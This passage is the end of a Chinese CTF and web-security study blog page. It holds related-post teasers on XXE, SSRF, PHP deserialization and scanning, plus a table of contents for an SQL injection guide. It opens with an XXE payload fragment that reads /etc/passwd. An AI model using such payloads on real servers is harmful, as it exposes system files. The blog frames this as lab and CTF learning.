&quot;file:///etc/passwd&quot;&gt;]&gt;&lt;root&gt;&amp;xxe;&lt;/root&gt; 如果 XML 解析器允许加载外部实体，并把解析结果放入应用输出或错误信息中，&amp;xxe; 就可能被替换为服务器上的文件内容。 XXE 的常见影响包括：  读取服务器本地文件； 以服务器身份发起 HTTP 请求，形成 SSRF； 在盲场景下通过外部 DTD 把数据带到攻击者控制的服务器； 解析器错误信息中泄漏文件路径或内容； 通过实体扩展造成拒绝服务； 在特定环境中结合...</div></div></div></a><a class="pagination-related" href="/2025/01/16/crypto-study/" title="crypto_study"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-01-16</div><div class="info-item-2">crypto_study</div></div><div class="info-2"><div class="info-item-1">NSSCTF平台 [SWPUCTF 2021 新生赛]traditional 【题目】 西方的二进制数学的发明者莱布尼茨，从中国的八卦图当中受到启发，演绎并推论出了数学矩阵，最后创造的二进制数学。二进制数学的诞生为计算机的发明奠定了理论基础。而计算机现在改变了我们整个世界，改变了我们生活，而他的源头却是来自于八卦图。现在，给你一组由八卦图方位组成的密文，你能破解出其中的含义吗？ 震坤艮 震艮震 坤巽坤 坤巽震 震巽兑 震艮震 震离艮 震离艮 【题解】 从网上随便找一张八卦图，看看怎么个事。  《太平御览》：“伏羲坐于方坛之上，听八风之气，乃画八卦。”以“—”为阳，以“–”为阴，组成八卦：乾为天，坤为地，震为雷，巽为风，坎为水，艮为山、离为火，兑为泽，以类万物之情。 然后翻译一下：震坤艮 震艮震 坤巽坤 坤巽震 震巽兑 震艮震 震离艮 震离艮 得到：001000100 001100001 000110000 000110001 001110011 001110001 001101100 001101100 二进制我只能想到ASCII，但是似乎多了一位，那就删掉一个0试一试。。。 【...</div></div></div></a><a class="pagination-related" href="/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" title="PHP反序列化（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-06-30</div><div class="info-item-2">PHP反序列化（更新中）</div></div><div class="info-2"><div class="info-item-1"> 前言 PHP 的 serialize() 和 unserialize() 用于在字符串与 PHP 值之间转换，本身并不是漏洞。真正的风险在于：当攻击者可以控制传给 unserialize() 的字符串时，他就能决定“重建哪个类的对象”以及“对象的属性是什么”。如果应用里存在合适的类，反序列化过程中自动调用的魔术方法就可能把这些属性送进 eval()、include()、system()、文件操作或数据库查询等危险位置。 因此，PHP 反序列化漏洞通常不是某一个函数单独造成的，而是下面这条链的组合： 1可控输入 → unserialize() → 魔术方法自动触发 → POP 链 → 危险操作 CTF 中常见的考点也因此分为：寻找可控入口、从源码中拼接 POP 链、绕过 __wakeup() 或字符串过滤、构造 Phar/Session 触发条件，以及复用框架已有的组件链。  本文的代码和 payload 仅用于本地实验、CTF 靶场和已获授权的安全测试。   一、PHP 序列化基础  1.1 序列化格式 先记住最基础的格式：类型标识、长度和内容。字符串的长度单位是字节，不是字符...</div></div></div></a><a class="pagination-related" href="/2024/08/23/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" title="漏洞扫描"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-23</div><div class="info-item-2">漏洞扫描</div></div><div class="info-2"><div class="info-item-1">前言 漏洞扫描是一种自动化的网络安全评估方法，旨在检测计算机系统、网络或网络应用程序中的安全漏洞。其基本目的是帮助组织识别和评估可能被黑客利用的安全缺陷，从而及时采取措施进行修复，以保护信息系统的安全。以下是漏洞扫描的几个关键点：   扫描过程：   信息收集：收集目标系统的相关信息，如操作系统类型、开放的服务和端口等。   检测识别：根据收集的信息，检测系统中可能存在的已知漏洞。   评估分析：分析检测到的漏洞，评估其可能对系统安全造成的影响。   报告生成：生成详细的扫描报告，列出发现的漏洞和推荐的安全加固措施。     扫描类型：   网络扫描：检测网络中的设备和服务，如防火墙、路由器、交换机等。   主机扫描：针对单个主机进行深入的漏洞检测。   应用程序扫描：专注于Web应用程序或软件中的安全漏洞。     用途：   合规性要求：许多行业标准和法规要求定期进行漏洞扫描。   风险管理：帮助组织了解其面临的安全风险，并进行优先级排序。   安全加固：通过识别和修复漏洞来增强系统的安全性。     通过定期的漏洞扫描，组织可以及时发现并修复安全漏洞，降低被攻击的风险，是维...</div></div></div></a><a class="pagination-related" href="/2026/12/28/SSRF/" title="SSRF（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-28</div><div class="info-item-2">SSRF（更新中）</div></div><div class="info-2"><div class="info-item-1"> 前言 SSRF（Server-Side Request Forgery，服务端请求伪造）是指攻击者能够影响服务器发出的网络请求，使服务器替自己访问原本无法直接访问的资源。 常见场景包括：  图片 URL 加载、远程头像下载； URL 预览、RSS 抓取、Webhook 回调； 网页截图、PDF 生成、链接检查； 代理接口、文件下载接口； 导入远程文件、解析外部 XML 或 SVG； 后台健康检查、内网服务探测。  服务器通常处于比浏览器更靠近内部网络的位置。一个看似普通的“帮我请求这个 URL”功能，可能被用来访问 127.0.0.1、内网管理后台、云实例元数据服务或其他受信任的内部接口。  本文的测试对象仅限本地靶场、CTF 和已获授权的系统。   一、SSRF 的形成与分类  1.1 形成原因 危险代码通常长这样： 123$url = $_GET[&#x27;url&#x27;];$response = file_get_contents($url);echo $response; 或者： 123456$url = $_GET[&#x27;url&#x27;];$ch = ...</div></div></div></a><a class="pagination-related" href="/2024/08/13/HTTP%E8%AF%B7%E6%B1%82%E5%8F%8ABurp%20Suite%E7%9A%84%E4%BD%BF%E7%94%A8%EF%BC%88%E6%9B%B4%E6%96%B0%E4%B8%AD%EF%BC%89/" title="HTTP请求及Burp Suite的使用（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-13</div><div class="info-item-2">HTTP请求及Burp Suite的使用（更新中）</div></div><div class="info-2"><div class="info-item-1">前言 HTTP请求是客户端（通常是用户的网页浏览器）与服务器之间进行通信的一种方式。它遵循超文本传输协议（HTTP, Hypertext Transfer Protocol）的标准，用于在Web上传输数据。 以下是HTTP请求的基本组成部分和过程： 1. HTTP请求的组成部分 一个HTTP请求通常包含以下几个部分：   请求行：包括请求方法、URL和HTTP版本。   请求头（Headers）：包含关于客户端环境和请求本身的信息，例如用户代理、内容类型、接受类型等。   空行：请求头和请求体之间必须有一个空行。   请求体（Body）：包含要发送给服务器的数据，不是所有请求都有请求体。   2. HTTP请求方法 以下是一些常见的HTTP请求方法：   GET：请求指定的资源。   POST：向服务器提交数据，通常用于提交表单或上传文件。   PUT：更新服务器上的资源。   DELETE：删除服务器上的资源。   HEAD：类似于GET请求，但服务器不会返回请求体，只返回响应头。   OPTIONS：用于描述目标资源的通信选项。   PATCH：用于对资源进行部分更新。   ...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/konami2026ending.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Astronomia001</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">18</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">5</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">2</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">1.</span> <span class="toc-text"> 前言</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">2.</span> <span class="toc-text"> 一、SQL 注入基础</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.1.</span> <span class="toc-text"> 1.1 漏洞形成的原因</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.2.</span> <span class="toc-text"> 1.2 常见输入入口</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.3.</span> <span class="toc-text"> 1.3 判断注入点</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.4.</span> <span class="toc-text"> 1.4 闭合与注释</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">3.</span> <span class="toc-text"> 二、手工注入流程（以 MySQL 为例）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.1.</span> <span class="toc-text"> 2.1 判断列数</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.2.</span> <span class="toc-text"> 2.2 联合查询获取数据</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.3.</span> <span class="toc-text"> 2.3 常用函数</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">4.</span> <span class="toc-text"> 三、常见注入类型</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.1.</span> <span class="toc-text"> 3.1 报错注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.2.</span> <span class="toc-text"> 3.2 布尔盲注</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.3.</span> <span class="toc-text"> 3.3 时间盲注</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.4.</span> <span class="toc-text"> 3.4 堆叠注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.5.</span> <span class="toc-text"> 3.5 二次注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.6.</span> <span class="toc-text"> 3.6 宽字节注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.7.</span> <span class="toc-text"> 3.7 文件读取、文件写入与命令执行</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">5.</span> <span class="toc-text"> 四、过滤与 WAF 绕过</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.1.</span> <span class="toc-text"> 4.1 常见变形</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.2.</span> <span class="toc-text"> 4.2 绕过 information_schema</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.3.</span> <span class="toc-text"> 4.3 少用逗号、引号或空格</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.4.</span> <span class="toc-text"> 4.4 注意 URL 编码层次</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.5.</span> <span class="toc-text"> 4.5 sqlmap 的 tamper 脚本</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">6.</span> <span class="toc-text"> 五、sqlmap 的使用</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">6.1.</span> <span class="toc-text"> 5.1 准备请求</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">6.2.</span> <span class="toc-text"> 5.2 常用命令</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">6.3.</span> <span class="toc-text"> 5.3 使用建议</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">7.</span> <span class="toc-text"> 六、不同数据库的差异</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">7.1.</span> <span class="toc-text"> 6.1 指纹识别</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">7.2.</span> <span class="toc-text"> 6.2 语法对比</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">7.3.</span> <span class="toc-text"> 6.3 其他数据库示例</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">8.</span> <span class="toc-text"> 七、CTF 常见场景</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.1.</span> <span class="toc-text"> 7.1 登录绕过</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.2.</span> <span class="toc-text"> 7.2 搜索型注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.3.</span> <span class="toc-text"> 7.3 排序与 LIMIT 注入</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.4.</span> <span class="toc-text"> 7.4 PHP 与 ORM 中的危险写法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.5.</span> <span class="toc-text"> 7.5 布尔盲注脚本模板</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">9.</span> <span class="toc-text"> 八、修复与防御</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">9.1.</span> <span class="toc-text"> 8.1 使用参数化查询</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">9.2.</span> <span class="toc-text"> 8.2 标识符使用白名单</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">9.3.</span> <span class="toc-text"> 8.3 LIKE 查询</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">9.4.</span> <span class="toc-text"> 8.4 其他防线</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">9.5.</span> <span class="toc-text"> 8.5 常见错误做法</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">10.</span> <span class="toc-text"> 九、CTF 检查清单</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">11.</span> <span class="toc-text"> 十、参考资料</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/XXE/" title="XXE（更新中）">XXE（更新中）</a><time datetime="2026-12-28T05:03:00.000Z" title="发表于 2026-12-28 13:03:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/SSRF/" title="SSRF（更新中）">SSRF（更新中）</a><time datetime="2026-12-28T05:02:00.000Z" title="发表于 2026-12-28 13:02:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%EF%BC%88%E6%9B%B4%E6%96%B0%E4%B8%AD%EF%BC%89/" title="文件上传漏洞（更新中）">文件上传漏洞（更新中）</a><time datetime="2026-12-28T05:01:00.000Z" title="发表于 2026-12-28 13:01:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/XSS/" title="XSS（更新中）">XSS（更新中）</a><time datetime="2026-12-28T05:00:00.000Z" title="发表于 2026-12-28 13:00:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/06/19/%E8%81%9A%E7%B1%BB%E7%AE%97%E6%B3%95/" title="聚类算法">聚类算法</a><time datetime="2026-06-19T02:59:03.000Z" title="发表于 2026-06-19 10:59:03">2026-06-19</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/top_img.png);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Astronomia001</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 6.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.5.5</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
